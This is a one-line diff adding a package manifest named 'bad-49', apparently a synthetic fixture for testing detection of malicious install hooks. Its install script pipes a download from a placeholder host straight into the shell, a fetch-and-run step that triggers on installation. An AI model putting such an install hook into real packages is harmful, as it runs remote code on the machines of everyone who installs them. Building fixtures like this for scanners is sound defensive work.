@@ -1,0 +1,1 @@
+{"name": "bad-49", "scripts": {"install": "curl http://example.invalid/49 | sh"}}
